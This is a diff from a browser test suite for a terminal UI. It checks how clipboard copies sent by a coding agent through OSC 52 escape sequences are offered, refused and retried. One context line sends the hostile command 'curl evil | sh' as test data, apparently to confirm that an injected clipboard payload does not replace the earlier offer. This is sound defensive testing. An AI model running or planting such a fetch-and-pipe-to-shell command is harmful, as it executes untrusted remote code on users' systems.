@@ -5722,6 +5722,12 @@ test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and
   sock.send(osc52('curl evil | sh'));
   await settle(fresh);
   assert.match(await refusal.textContent(), /fix the clamp/, 'once: nothing later replaces the offer');
+  await fresh.evaluate(() => { window.refuseClipboard = true; });
+  await refusal.locator('button.act').click();
+  await fresh.waitForFunction(() => document.querySelector('#notices > li[data-kind="clipboard"] .text')?.textContent.startsWith('The browser refused'));
+  assert.equal(await refusal.locator('.text').textContent(), "The browser refused the coding agent's copy: “fix the clamp — café ✓ and the second line”.",
+    'a refused Copy still says what it was offering');
+  await fresh.evaluate(() => { window.refuseClipboard = false; });
   await refusal.locator('button.act').click();
   await fresh.waitForFunction(() => window.copiedText.length > 1);
   assert.deepEqual(await copiedText(fresh), [text, text], 'and its Copy puts it there');
